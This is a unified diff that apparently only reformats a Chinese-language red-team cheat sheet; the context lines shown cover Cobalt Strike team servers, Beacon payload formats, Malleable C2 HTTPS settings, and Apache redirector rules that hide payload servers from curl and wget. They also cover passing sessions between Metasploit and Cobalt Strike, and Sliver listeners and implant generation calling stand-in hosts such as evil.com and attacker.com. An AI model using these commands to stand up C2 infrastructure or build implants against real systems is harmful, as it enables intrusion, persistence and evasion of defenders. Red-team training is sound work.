@@ -41,6 +41,7 @@
 ### Cobalt Strike 基础
 
 **启动 Team Server：**
+
 ```bash
 # 在 tmux 会话中运行，防止 SSH 断开时进程关闭
 ./teamserver <IP> <Password> <Malleable_C2_Profile>
@@ -79,7 +80,7 @@
 ### Beacon 载荷格式
 
 | 格式 | 说明 |
-| ------|------|
+| ------ | ------ |
 | HTML Application | HTA 文件（x86 only） |
 | MS Office Macro | VBA 代码（x86/x64） |
 | Stager Payload | C/C#/PowerShell/Python/VBA stager |
@@ -189,6 +190,7 @@ keytool -importkeystore -srckeystore keystore.p12 \
 ### HTTPS Listener 配置
 
 在 Malleable C2 Profile 中：
+
 ```
 https-certificate {
     set keystore "cobaltstrike.store";
@@ -213,6 +215,7 @@ autossh -M 0 -N -R 0.0.0.0:8443:localhost:443 \
 ### .htaccess 重写规则
 
 **基础阻止规则：**
+
 ```apache
 RewriteEngine on
 # 阻止 curl/wget
@@ -221,6 +224,7 @@ RewriteRule .* - [F]
 ```
 
 **User Agent 规则：**
+
 ```apache
 # 仅允许特定 UA
 RewriteCond %{HTTP_USER_AGENT} "Windows NT 10.0" [NC]
@@ -228,6 +232,7 @@ RewriteRule .* https://localhost:8443/win-payload [P]
 ```
 
 **Cookie 规则：**
+
 ```apache
 # 仅当存在特定 Cookie 时代理
 RewriteCond %{HTTP_COOKIE} TestCookie [NC]
@@ -235,6 +240,7 @@ RewriteRule .* https://localhost:8443/cookie-test [P]
 ```
 
 **URI / Query 规则（精确匹配 C2 Profile）：**
+
 ```apache
 RewriteEngine on
 
@@ -276,7 +282,7 @@ python3 cs2modrewrite.py \
 **主机轮换策略：**
 
 | 策略 | 说明 |
-|------|------|
+| ------ | ------ |
 | round-robin | 按顺序循环 |
 | random | 随机选择 |
 | failover | 故障转移（连续失败 N 次后切换） |
@@ -301,6 +307,7 @@ python3 cs2modrewrite.py \
 - x64 staging: URI 字符十进制和 ÷ 256 余数 = 93
 
 **安全加固：**
+
 ```
 # 完全禁用 staging
 set host_stage "false";
@@ -309,6 +316,7 @@ set host_stage "false";
 ### External C2
 
 **架构：**
+
 ```
 Team Server ←→ Controller ←→ Client ←→ Beacon
     (TCP:2222)    (任意协议)    (SMB命名管道)
@@ -380,6 +388,7 @@ remote-exec wmi <target> <cmd>   # WMI 远程执行
 ### MSF & CS 联动
 
 **CS 传递会话至 MSF：**
+
 ```bash
 # MSF 端：
 use exploit/multi/handler
@@ -392,6 +401,7 @@ run
 ```
 
 **MSF 传递会话至 CS：**
+
 ```bash
 # CS 端：建立 HTTP 监听器
 
@@ -424,11 +434,13 @@ sliver > armory install [name]     # 安装扩展
 ### 监听器配置
 
 **MTLS 监听器：**
+
 ```bash
 sliver > mtls --lport 8888 --lhost 0.0.0.0 --persistent
 ```
 
 **HTTP/HTTPS 监听器：**
+
 ```bash
 # HTTP
 sliver > http --lport 80 --lhost 0.0.0.0 --domain evil.com --website blog --persistent
@@ -442,17 +454,20 @@ sliver > https --lport 443 --cert /path/cert.pem --key /path/key.pem --persisten
 ```
 
 **DNS 监听器：**
+
 ```bash
 sliver > dns --lport 53 --lhost 0.0.0.0 --domain evil.com --persistent
 ```
 
 **WireGuard 监听器：**
+
 ```bash
 sliver > wg --lport 53 --lhost 0.0.0.0 --key-port 1337 --nport 8888 --persistent
 sliver > wg-config --save client.conf
 ```
 
 **分阶段监听器：**
+
 ```bash
 sliver > stage-listener --url tcp://192.168.1.10:8080 --profile my-profile --prepend-size
 sliver > stage-listener --url https://stager.evil.com --profile my-profile \
@@ -462,6 +477,7 @@ sliver > stage-listener --url https://stager.evil.com --profile my-profile \
 ### Payload 生成
 
 **基本生成：**
+
 ```bash
 # Windows
 sliver > generate --mtls attacker.com --os windows --arch amd64 --save implant.exe
@@ -474,6 +490,7 @@ sliver > generate --mtls primary.com,backup.com --http http1.com,http2.com --dns
 ```
 
 **高级选项：**
+
 ```bash
 # 执行限制
 sliver > generate --mtls attacker.com --limit-datetime "2023-12-31T23:59:59Z"
@@ -499,6 +516,7 @@ sliver > generate --mtls attacker.com,badattacker.com --strategy rd  # 随机域
 ```
 
 **使用 Profiles：**
+
 ```bash
 sliver > profiles new                    # 创建新配置
 sliver > profiles                        # 列出配置
